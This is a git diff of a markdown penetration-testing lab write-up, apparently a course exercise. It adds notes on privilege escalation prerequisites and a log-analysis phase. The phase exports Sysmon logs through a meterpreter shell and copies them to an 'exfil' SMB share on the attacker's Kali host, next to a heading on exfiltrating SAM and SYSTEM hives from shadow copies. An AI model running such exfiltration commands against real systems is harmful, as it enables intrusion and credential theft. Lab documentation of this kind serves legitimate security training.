@@ -291,6 +291,9 @@ vssadmin list shadows
 ```
 <img width="706" height="459" alt="{CD5D3467-6FBA-4974-8FDC-2709555330F8}" src="https://github.com/user-attachments/assets/f7bd0f44-8fe3-454d-be1b-bb1b1ed08b5b" />
 
+## Phase 2 link
+`getprivs` from Phase 2 confirmed standard user privilege level with no administrative tokens making LPE necessary
+`sysinfo` confirmed Windows 10 build 1809, a version where AlwaysInstallElevated misconfiguration is fully exploitable
 
 ## Exfiltrate Volume Shadow Copies
 ### Copy SAM and SYSTEM hives form shadow copy
@@ -329,8 +332,36 @@ unzip /home/kali/Desktop/smb_exfil/shadow_exfil.zip -d /home/kali/Desktop/smb_ex
 Extracted files:<br>
 <img width="415" height="135" alt="image" src="https://github.com/user-attachments/assets/70d80f80-8426-4690-a0a1-18c25d55404e" />
 
+# Phase 5: Log Analysis and Detection Evasion Review
+## Log Collection
+In your meterpreter shell, filter logs for Process Creation and save to a `.txt` file:
+```
+powershell -Command "wevtutil qe Microsoft-Windows-Sysmon/Operational '/q:*[System[EventID=1]]' /f:text /rd:true | Out-File C:\temp\sysmon_logs.txt"
+```
+> Through powershell because it handles redirection better
+
+25MB file in C:\temp:<br>
+<img width="707" height="380" alt="{E36085FE-7AAF-44B9-B175-5170AF72E456}" src="https://github.com/user-attachments/assets/9f4723f0-4832-487a-ae2c-c71931592e98" />
+
+Transfer via smb
+```
+net use \\<KALI_IP>\exfil <samba password> /user:champuser
+copy C:\temp\sysmon_logs.txt \\<KALI_IP>\exfil\sysmon_logs.txt
+```
+Successful transfer:<br>
+<img width="680" height="146" alt="{250D525D-A806-406E-841C-90C7D046ECD9}" src="https://github.com/user-attachments/assets/b6eaa8c6-6696-4394-be9d-96df03504431" />
+
+Check it landed correctly
+```
+ls -lh /home/champuser/Desktop/smb_exfil/sysmon_logs.txt
+```
+Output:
+<img width="538" height="69" alt="{FC9D6313-EAB1-4AF8-A4E6-A3B50F9B804F}" src="https://github.com/user-attachments/assets/c89ee4a0-427c-4329-aab4-802d6066a285" />
+
+## Execution Hunting
+
+## Detection Review
 
 ## Report
 
 
-# Phase 5: Log Analysis and Detection Evasion Review
